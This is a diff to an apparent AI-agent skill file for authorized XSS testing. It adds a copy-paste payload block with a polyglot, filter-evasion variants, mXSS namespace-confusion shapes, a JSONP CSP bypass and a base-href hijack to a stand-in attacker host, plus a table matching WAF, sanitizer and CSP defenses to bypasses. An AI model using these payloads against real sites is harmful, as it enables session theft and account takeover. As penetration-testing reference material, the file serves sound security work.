@@ -1,7 +1,7 @@
 ---
 name: godmode-xss
 description: "Cross-site scripting for authorized web testing: detect and exploit reflected, stored, DOM-based, and mutation (mXSS) XSS across classic and SPA stacks. Covers context-aware payload crafting (HTML, attribute, JS, URL, CSS), DOM source→sink tracing, framework-specific sinks and bypasses (Angular sandbox/CSTI, React dangerouslySetInnerHTML, Vue v-html), sanitizer bypass (DOMPurify mXSS), CSP bypass (JSONP, strict-dynamic, DOM clobbering), dangling markup, WAF/filter evasion, and real post-exploitation beyond alert(1): cookie/token theft, session riding, and full account takeover. Load when testing any parameter, header, path, DOM sink, postMessage, or stored field that renders into a page, or when triaging suspected XSS or a sanitizer/CSP bypass."
-version: "1.0.0"
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application / Single-page app"
@@ -87,6 +87,32 @@ sources:
     url: "https://www.cs.jhu.edu/~susuyu/assets/domino/DEFCON%2033_%20DOMino%20Effect.pdf"
     date: "2025-08"
     kind: talk
+  - title: "PortSwigger Research — HyperText Mischief Language (15-sanitizer mXSS survey, Gareth Heyes)"
+    url: "https://portswigger.net/research/hypertext-mischief-language"
+    date: "2025-12"
+    kind: research
+  - title: "PortSwigger Research — Scalable Vector Grief (SVG-based XSS)"
+    url: "https://portswigger.net/research/scalable-vector-grief"
+    kind: research
+  - title: "PortSwigger Research — Bypassing Firefox's HTML Sanitizer API"
+    url: "https://portswigger.net/research/bypassing-firefoxs-html-sanitizer-api"
+    kind: research
+  - title: "PortSwigger Research — Achieving the impossible: XSS in innerHTML without equals"
+    url: "https://portswigger.net/research/achieving-the-impossible-xss-in-innerhtml-without-equals"
+    kind: research
+  - title: "PortSwigger Research — Abusing JavaScript frameworks to bypass XSS mitigations"
+    url: "https://portswigger.net/research/abusing-javascript-frameworks-to-bypass-xss-mitigations"
+    kind: research
+  - title: "PortSwigger Research — Blind trust: stealing credentials through CSP"
+    url: "https://portswigger.net/research/blind-trust-stealing-credentials-through-csp"
+    date: "2026-11"
+    kind: research
+  - title: "PortSwigger Daily Swig — DOMPurify mXSS via MathML namespace confusion"
+    url: "https://portswigger.net/daily-swig/dompurify-mutation-xss-bypass-achieved-through-mathml-namespace-confusion"
+    kind: research
+  - title: "Sonar — mXSS: the vulnerability hiding in your code"
+    url: "https://www.sonarsource.com/blog/mxss-the-vulnerability-hiding-in-your-code/"
+    kind: research
   - title: "HackTricks — XSS (Cross Site Scripting)"
     url: "https://book.hacktricks.xyz/pentesting-web/xss-cross-site-scripting"
     kind: research
@@ -239,6 +265,40 @@ When you can inject HTML but not `<script>`/event handlers (markdown renderers, 
 
 ---
 
+## Payload Arsenal
+
+High-signal, context-first selection below. The **exhaustive copy-paste set** — every context breakout, tagless/attributeless/parens-less variant, polyglots, CSP-bypass gadgets, framework sinks (Angular/React/Vue/Svelte/Next/htmx), SVG/MathML mXSS shapes, sanitizer-specific bypasses, and exfil/ATO payloads — is in [`arsenal.md`](arsenal.md). Fingerprint the context, sanitizer, and CSP first; pick the matching block, don't spray.
+
+```html
+<!-- POLYGLOT: one string that fires in HTML-text, attribute, script-string, and comment contexts -->
+jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
+<!-- HTML text -->
+<svg onload=alert(document.domain)>            <img src=x onerror=alert(document.domain)>
+<details open ontoggle=alert(1)>               <video><source onerror=alert(1)>
+<!-- quoted attribute, tag-breakout filtered → inject a handler -->
+" autofocus onfocus=alert(document.domain) tabindex=1 x="
+<!-- no parentheses / no spaces -->
+<svg onload=alert`1`>        <svg/onload=alert(1)>        <img/src/onerror=alert(1)>
+<!-- no "alert"/"eval" literal: build the name -->
+<svg onload="window['al'+'ert'](document.domain)">
+<img src=x onerror="top[/al/.source+/ert/.source]`1`">
+<!-- script-string context breakouts -->
+'-alert(document.domain)-'        \'-alert(1)//        </script><svg onload=alert(1)>
+<!-- URL/href context -->
+javascript:alert(document.domain)                 data:text/html,<script>alert(1)</script>
+<!-- entity-decoded inside attributes -->
+<a href="javascript&colon;alert(1)">x</a>         <a href="&#106;avascript:alert(1)">x</a>
+<!-- mXSS: foreign-content / namespace confusion the parser rewrites after sanitizer approval -->
+<math><mtext><table><mglyph><style><!--</style><img src onerror=alert(1)>
+<svg><style>&lt;img src onerror=alert(1)&gt;
+<!-- CSP bypass via JSONP on an allowlisted host -->
+<script src="https://allowed.cdn/jsonp?callback=alert(document.domain)//"></script>
+<!-- CSP: missing base-uri → hijack relative script loads -->
+<base href="//evil.example/">
+```
+
+---
+
 ## Current Techniques & Recent CVEs
 
 Keep dated and sourced; refresh on every `last_verified` bump. Verify fix versions against the vendor release notes before reporting.
@@ -249,14 +309,31 @@ Keep dated and sourced; refresh on every `last_verified` bump. Verify fix versio
 | 2024-09 | **CVE-2024-45801 — related nesting bypass** | DOMPurify (pre-fix branches) | Second nesting route; backporters must take both — GHSA / GitLab advisory |
 | 2025-02 | **CVE-2025-26791 — SAFE_FOR_TEMPLATES regex bypass** | DOMPurify < 3.2.4 with `SAFE_FOR_TEMPLATES` | Template-literal handling lets `${}` survive sanitization — NVD |
 | 2025-08 | **DOMino Effect — automated clobbering gadget discovery** | Sites reusing popular client libs (e.g. Google API client gadgets) | Tooling to auto-find clobbering→XSS gadgets; cites DOM-clobbering XSS CVEs — DEF CON 33 |
+| 2025-12 | **HyperText Mischief Language — 15-sanitizer mXSS survey** (Gareth Heyes) | symfony/html-sanitizer, AntiSamy, Loofah, OWASP java-html-sanitizer, HtmlSanitizer (.NET), and more across JS/PHP/Java/.NET/Python/Rust/Ruby | New mXSS via a modern HTML feature that streams a `<template>`'s content into a location marked by a processing instruction; a raw-text `<style>` reparses when moved into MathML/SVG. Verify each lib's current patch — PortSwigger Research |
+| 2024–2025 | **DOMPurify mXSS via MathML/SVG namespace confusion** | DOMPurify + browsers that mutate foreign content on reserialization | Serialization of foreign content yields a live `<img onerror>` after approval; tied to CVE-2024-47875 / -45801 class — PortSwigger Daily Swig / Cure53 |
+| ongoing | **Scalable Vector Grief — SVG as a persistent XSS carrier** | Apps that store/serve user SVG inline or same-origin | `<svg>` with `<script>`/`<foreignObject>`/animated `href`; inline SVG runs script in the host origin — PortSwigger Research |
+| 2026-11 | **Blind trust — stealing credentials through CSP** | Apps whose CSP `report-uri`/form handling leaks via policy | CSP itself abused to exfiltrate credentials/secrets; relevant when scripting is blocked — PortSwigger Research |
+| ongoing | **Firefox Sanitizer API (`setHTML`) bypasses** | Sites adopting the native `Element.setHTML()`/Sanitizer API as a DOMPurify replacement | Native sanitizer is not automatically safe; parser quirks still mutate — PortSwigger Research |
+| ongoing | **XSS in innerHTML without `=`** | Filters that block `=` in handlers | Handler assignment achievable without an equals sign via parser tricks — PortSwigger Research |
 | ongoing | **CSP bypass via DOM clobbering** | `script-src` relying on a var the page reads for nonces/base | Clobber the config the loader trusts — PortSwigger research |
-| ongoing | **mXSS via namespace confusion (SVG/MathML/foreign content)** | Any HTML sanitizer + browser reserialization | Parser "fixes" markup into a live sink after approval — PortSwigger / Cure53 |
+| ongoing | **Framework-gadget CSP bypass** (Angular/Vue/etc. on allowlist) | `unsafe-eval` or an allowlisted framework host | Trusted framework interprets injected markup as code — PortSwigger "Abusing JS frameworks" |
 
-If you cannot confirm an exact CVE/fix version, cite the technique and the vendor advisory rather than guessing a number.
+If you cannot confirm an exact CVE/fix version, cite the technique and the vendor advisory rather than guessing a number. The DOMPurify CVEs (`2024-47875`, `2024-45801`, `2025-26791`) are all "upgrade to the latest build" fixes — report the exact `DOMPurify.version`.
 
 ---
 
-## WAF / Filter / Defense Bypass
+## Bypass Playbook
+
+Each bypass is tied to the defense it defeats. The **full playbook** — exhaustive WAF/filter evasion, the complete CSP-bypass decision matrix (JSONP, `strict-dynamic`, `unsafe-eval`, missing `base-uri`/`object-src`, nonce reuse/predictability, DOM clobbering, Trusted Types gaps), sanitizer-version-specific bypasses, and dangling-markup exfil — is in [`bypasses.md`](bypasses.md). Cross-surface WAF evasion lives in `godmode-waf-bypass`. **Fingerprint first:** read the CSP header/`<meta>`, identify the sanitizer and its version (`DOMPurify.version`), and probe the WAF before crafting.
+
+| Defense in place | Bypass class |
+|---|---|
+| WAF signature on `<script>`/`alert`/`on*=` | tagless/attributeless vectors, keyword-build, entity/encoding, case toggle, exotic tags (`<details ontoggle>`, `<marquee onstart>`) |
+| HTML sanitizer (DOMPurify et al.) | mXSS via foreign-content/namespace confusion + browser reserialization; version-specific gadget |
+| CSP `script-src` allowlist | JSONP on an allowlisted host; framework gadget; `strict-dynamic` trust propagation |
+| CSP without `base-uri`/`object-src` | `<base href>` relative-script hijack; `<object data="javascript:">` |
+| CSP nonce-based | DOM-clobber the config that supplies the nonce/loader; predictable/reused nonce |
+| Scripting fully blocked | dangling-markup injection to exfil CSRF tokens/secrets; CSP-report exfil |
 
 ### Filter evasion (character/keyword blocks)
 
@@ -379,4 +456,7 @@ dalfox url 'https://target/?q=FUZZ'      python3 xsstrike.py -u 'https://target/
 - PayloadsAllTheThings — XSS Injection — https://github.com/swisskyrepo/PayloadsAllTheThings
 - DOMPurify advisories — CVE-2024-47875, CVE-2024-45801, CVE-2025-26791 — https://github.com/cure53/DOMPurify/security/advisories
 - DEF CON 33 — DOMino Effect (DOM clobbering gadget discovery, 2025)
+- PortSwigger Research — HyperText Mischief Language (2025 15-sanitizer mXSS survey), Scalable Vector Grief, Bypassing Firefox's HTML Sanitizer API, XSS in innerHTML without equals, Abusing JS frameworks, Blind trust: stealing credentials through CSP — https://portswigger.net/research
+- Sonar — mXSS: the vulnerability hiding in your code — https://www.sonarsource.com/blog/mxss-the-vulnerability-hiding-in-your-code/
+- Companion files in this skill folder: `arsenal.md` (full payloads), `bypasses.md` (full WAF/CSP/sanitizer bypasses)
 - HackTricks — XSS — https://book.hacktricks.xyz/pentesting-web/xss-cross-site-scripting
